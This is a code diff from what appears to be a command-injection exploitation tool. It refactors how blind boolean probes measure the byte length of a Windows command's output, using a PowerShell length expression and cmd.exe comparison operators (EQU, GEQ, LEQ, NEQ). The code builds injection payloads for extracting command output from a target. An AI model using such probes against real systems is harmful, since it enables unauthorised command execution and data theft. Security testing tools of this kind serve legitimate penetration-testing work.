@@ -174,6 +174,17 @@ def decision(separator, TAG, output_length, holds=True):
   return checks.terminate_payload(payload, separator, keep_output=separator == settings.PIPE_SEPARATOR)
 
 """
+How many bytes a Windows command printed, worked out on the target, and the cmd.exe comparison that
+stands for each of the operators a length is asked with.
+"""
+def windows_length(cmd):
+  return ("powershell.exe -InputFormat none write " +
+          checks.windows_output_bytes(checks.windows_output_text(cmd)) + ".length")
+
+def windows_operator(operator):
+  return {"-eq": "EQU", "-ge": "GEQ", "-le": "LEQ", "-ne": "NEQ"}.get(operator, "EQU")
+
+"""
 How many bytes the command's output is, asked as a comparison so that it can be bisected.
 
 Built with the separator under test and nothing else. Where that separator cannot carry the answer
@@ -189,10 +200,7 @@ def get_length(separator, cmd, candidate_length, operator="-eq"):
     return ""
   if settings.TARGET_OS == settings.OS.WINDOWS:
     chain = checks.windows_separator(separator)
-    return checks.windows_boolean_probe(chain,
-      "powershell.exe -InputFormat none write " +
-      checks.windows_output_bytes(checks.windows_output_text(cmd)) + ".length",
-      {"-eq": "EQU", "-ge": "GEQ", "-le": "LEQ", "-ne": "NEQ"}.get(operator, "EQU"), candidate_length)
+    return checks.windows_boolean_probe(chain, windows_length(cmd), windows_operator(operator), candidate_length)
   if separator == settings.PIPE_SEPARATOR:
     measured = _piped_length(word)
     payload = separator + _decide(separator, measured + settings.SINGLE_WHITESPACE + operator +
